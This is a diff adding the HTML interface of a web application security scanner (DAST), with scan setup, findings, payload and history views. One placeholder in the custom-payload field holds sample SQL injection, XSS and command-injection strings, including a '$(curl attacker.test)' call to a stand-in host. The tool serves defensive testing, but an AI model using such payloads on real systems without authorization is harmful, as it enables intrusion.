@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title> DAST </title>
+  <link rel="stylesheet" href="/static/css/style.css" />
+  <style>
+    .results-header {
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+    .results-header .btn-primary { white-space: nowrap; }
+    .summary-card {
+      cursor: pointer;
+      transition: transform 0.12s, box-shadow 0.12s, border-color 0.12s;
+    }
+    .summary-card:hover { transform: translateY(-2px); }
+    .summary-card.selected { border-color: var(--accent); box-shadow: 0 0 0 1px var(--accent); }
+  </style>
+</head>
+<body>
+
+<!-- ── Sidebar ── -->
+<aside class="sidebar">
+  <div class="logo">
+    <svg width="28" height="28" viewBox="0 0 28 28" fill="none">
+      <circle cx="14" cy="14" r="13" stroke="#6c63ff" stroke-width="2"/>
+      <path d="M9 14l3 3 7-7" stroke="#6c63ff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </svg>
+    <span>DAST</span>
+  </div>
+  <nav>
+    <a href="#" class="nav-link active" data-view="scan">
+      <svg viewBox="0 0 20 20"><circle cx="8" cy="8" r="5" stroke="currentColor" stroke-width="1.5" fill="none"/><path d="M13 13l4 4" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      New Scan
+    </a>
+    <a href="#" class="nav-link" data-view="results">
+      <svg viewBox="0 0 20 20"><rect x="3" y="3" width="14" height="14" rx="2" stroke="currentColor" stroke-width="1.5" fill="none"/><path d="M7 10h6M7 7h6M7 13h3" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Results
+    </a>
+    <a href="#" class="nav-link" data-view="history">
+      <svg viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" stroke="currentColor" stroke-width="1.5" fill="none"/><path d="M10 7v3l2 2" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      History
+    </a>
+  </nav>
+  
+</aside>
+
+<!-- ── Main ── -->
+<main class="main">
+
+  <!-- ── View: New Scan ── -->
+  <section id="view-scan" class="view active">
+    <header class="page-header">
+      <h1>New Scan</h1>
+    </header>
+
+    <div class="card scan-card">
+
+      <!-- Entry mode toggle -->
+      <div class="mode-toggle">
+        <button class="mode-btn active" id="btn-url" onclick="setMode('url')">
+          <svg viewBox="0 0 20 20"><path d="M13.5 6.5a4.95 4.95 0 010 7M6.5 13.5a4.95 4.95 0 010-7M8 12l4-4" stroke="currentColor" stroke-width="1.5" fill="none" stroke-linecap="round"/></svg>
+          Direct URL
+        </button>
+        <button class="mode-btn" id="btn-src" onclick="setMode('source_code')">
+          <svg viewBox="0 0 20 20"><path d="M6 8l-3 3 3 3M14 8l3 3-3 3M11 5l-2 10" stroke="currentColor" stroke-width="1.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+          Source Code
+        </button>
+      </div>
+
+      <!-- URL input -->
+      <div class="form-group" id="group-url">
+        <label>Target URL</label>
+        <input type="url" id="input-url"  onkeydown="if(event.key==='Enter'){event.preventDefault();startScan();}" />
+        
+      </div>
+
+      <!-- Source code input — paste the ENTIRE source, not a path -->
+      <div class="form-group hidden" id="group-src">
+        <label>Language / Framework</label>
+        <select id="input-lang">
+          <option value="python">Python (Flask / Django)</option>
+          <option value="node">Node.js (Express)</option>
+        </select>
+
+        <label style="margin-top:12px">Complete Source Code</label>
+        <textarea class="code-input" id="input-code" placeholder="Paste the entire application source code here (a single file is fine — e.g. your Flask app.py or Express app.js)."></textarea>
+        <p class="field-hint">
+          Pasted here (not a file path). This gets written to a temp
+          directory server-side, a minimal Dockerfile is generated for
+          the selected language, the image is built and run, and the
+          resulting live URL is scanned — same pipeline as the URL mode.
+        </p>
+
+        <label style="margin-top:12px">Container Port</label>
+        <input type="number" id="input-port" placeholder="5000" value="5000" />
+      </div>
+
+      <!-- Auth config -->
+      <div class="form-group">
+        <label>Authentication</label>
+        <select id="input-auth" onchange="onAuthChange()">
+          <option value="none">None</option>
+          <option value="basic">Basic </option>
+          <option value="bearer">Bearer token</option>
+          <option value="session">Session cookie</option>
+        </select>
+      </div>
+
+      <div class="form-group hidden" id="group-creds">
+        <div class="inline-fields">
+          <div>
+            <label>Username</label>
+            <input type="text" id="input-user" placeholder="admin" />
+          </div>
+          <div>
+            <label>Password</label>
+            <input type="password" id="input-pass" placeholder="••••••••" />
+          </div>
+        </div>
+      </div>
+
+      <!-- Scan mode -->
+      <div class="form-group">
+        <label>Scan Mode</label>
+        <div class="radio-group">
+          <label class="radio-label">
+            <input type="radio" name="scan_mode" value="online" checked /> Online (target is reachable now)
+          </label>
+          <label class="radio-label">
+            <input type="radio" name="scan_mode" value="offline" /> Offline (source only, no live target yet)
+          </label>
+        </div>
+      </div>
+
+      <!-- Scan strategy -->
+      <div class="form-group">
+        <label>Vigolium Strategy</label>
+        <select id="input-strategy">
+          <option value="lite">Lite (fast)</option>
+          <option value="balanced" selected>Balanced</option>
+          <option value="deep">Deep (thorough)</option>
+        </select>
+      </div>
+
+      <!-- Advanced: custom payloads -->
+      <button class="advanced-toggle" onclick="toggleAdvanced()" id="advanced-toggle-btn">▸ Advanced: add your own payloads</button>
+      <div class="form-group hidden" id="group-advanced">
+        <label>Custom Payloads (one per line)</label>
+        <textarea class="plain-input" id="input-payloads" placeholder="' OR '1'='1&#10;&lt;script&gt;alert(document.domain)&lt;/script&gt;&#10;$(curl attacker.test)"></textarea>
+        <p class="field-hint">
+          These are merged with Vigolium's own generated payloads and
+          shown in the fuzz agents' findings/report — use this for a
+          payload you specifically want tested, in addition to the
+          scanner's own module set.
+        </p>
+      </div>
+
+      <button class="btn-primary" id="btn-start" onclick="startScan()">
+        <svg viewBox="0 0 20 20"><polygon points="5,3 19,10 5,17" fill="currentColor"/></svg>
+        Start Scan
+      </button>
+    </div>
+
+    <!-- Live agent log (shown once scan starts) -->
+    <div class="card log-card hidden" id="log-panel">
+      <div class="log-header">
+        <h2>Live Agent Feed</h2>
+        <div class="agent-pills" id="agent-pills"></div>
+        <span class="status-badge" id="status-badge">Running</span>
+      </div>
+      <div class="log-body" id="log-body"></div>
+    </div>
+  </section>
+
+  <!-- ── View: Results ── -->
+  <section id="view-results" class="view">
+    <header class="page-header results-header">
+      <div>
+        <h1>Scan Results</h1>
+        <p class="subtitle" id="results-target">—</p>
+      </div>
+      <button class="btn-primary" id="btn-download-report" onclick="downloadReport()">
+        <svg viewBox="0 0 20 20"><path d="M10 3v10m0 0l-4-4m4 4l4-4M4 16h12" stroke="currentColor" stroke-width="1.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        Download Report
+      </button>
+    </header>
+
+    <!-- Summary cards -->
+    <div class="summary-row" id="summary-row">
+      <div class="summary-card critical" id="card-critical" onclick="filterBySeverity('critical')"><div class="count" id="cnt-critical">0</div><div class="label">Critical</div></div>
+      <div class="summary-card high" id="card-high" onclick="filterBySeverity('high')">    <div class="count" id="cnt-high">0</div>    <div class="label">High</div></div>
+      <div class="summary-card medium" id="card-medium" onclick="filterBySeverity('medium')">  <div class="count" id="cnt-medium">0</div>  <div class="label">Medium</div></div>
+      <div class="summary-card low" id="card-low" onclick="filterBySeverity('low')">     <div class="count" id="cnt-low">0</div>     <div class="label">Low</div></div>
+      <div class="summary-card info" id="card-info" onclick="filterBySeverity('info')">    <div class="count" id="cnt-info">0</div>    <div class="label">Info</div></div>
+    </div>
+
+    <!-- Agents run -->
+    <div class="card" id="agents-card" style="margin-bottom:20px">
+      <h3 style="margin:0 0 12px">Agents Run</h3>
+      <div class="agent-pills" id="agents-run-pills"></div>
+    </div>
+
+    <!-- Findings table -->
+    <div class="card" style="margin-bottom:20px">
+      <div class="table-header">
+        <h3>Findings</h3>
+        <div class="filter-row">
+          <select id="filter-severity" onchange="filterFindings()">
+            <option value="">All severities</option>
+            <option value="critical">Critical</option>
+            <option value="high">High</option>
+            <option value="medium">Medium</option>
+            <option value="low">Low</option>
+            <option value="info">Info</option>
+          </select>
+          <select id="filter-class" onchange="filterFindings()">
+            <option value="">All types</option>
+            <option value="XSS">XSS</option>
+            <option value="SQLi">SQLi</option>
+            <option value="CSRF">CSRF</option>
+            <option value="IDOR">IDOR</option>
+            <option value="SSRF">SSRF</option>
+          </select>
+        </div>
+      </div>
+      <div class="table-wrap">
+        <table id="findings-table">
+          <thead>
+            <tr>
+              <th>Severity</th>
+              <th>Type</th>
+              <th>Endpoint</th>
+              <th>Parameter</th>
+              <th>Agent</th>
+              <th>Confirmed</th>
+              <th></th>
+            </tr>
+          </thead>
+          <tbody id="findings-body"></tbody>
+        </table>
+        <p class="empty-state hidden" id="no-findings">No findings match the current filter.</p>
+      </div>
+    </div>
+
+    <!-- Payloads used -->
+    <div class="card">
+      <div class="table-header">
+        <h3>Payloads</h3>
+      </div>
+      <div class="payload-table-wrap">
+        <table id="payloads-table" class="payload-table">
+          <thead>
+            <tr>
+              <th>Vuln Class</th>
+              <th>Payload</th>
+              <th>Source</th>
+              <th>Target File / Line</th>
+            </tr>
+          </thead>
+          <tbody id="payloads-body"></tbody>
+        </table>
+        <p class="empty-state hidden" id="no-payloads">No payloads recorded for this scan.</p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ── View: History ── -->
+  <section id="view-history" class="view">
+    <header class="page-header">
+      <h1>Scan History</h1>
+      <p class="subtitle">All scans in this session</p>
+    </header>
+    <div class="card">
+      <table id="history-table">
+        <thead><tr><th>Target</th><th>Status</th><th>Scan ID</th><th></th></tr></thead>
+        <tbody id="history-body"></tbody>
+      </table>
+      <p class="empty-state" id="no-history">No scans yet.</p>
+    </div>
+  </section>
+
+</main>
+
+<!-- ── Finding detail modal ── -->
+<div class="modal-overlay hidden" id="modal-overlay" onclick="closeModal()">
+  <div class="modal" onclick="event.stopPropagation()">
+    <button class="modal-close" onclick="closeModal()">✕</button>
+    <h2 id="modal-title">Finding Detail</h2>
+    <div class="modal-grid" id="modal-grid"></div>
+    <div class="evidence-block">
+      <h4>Evidence</h4>
+      <pre id="modal-evidence"></pre>
+    </div>
+    <div class="payload-block">
+      <h4>Payload</h4>
+      <pre id="modal-payload"></pre>
+    </div>
+  </div>
+</div>
+
+<script src="/static/js/app.js"></script>
+</body>
+</html>
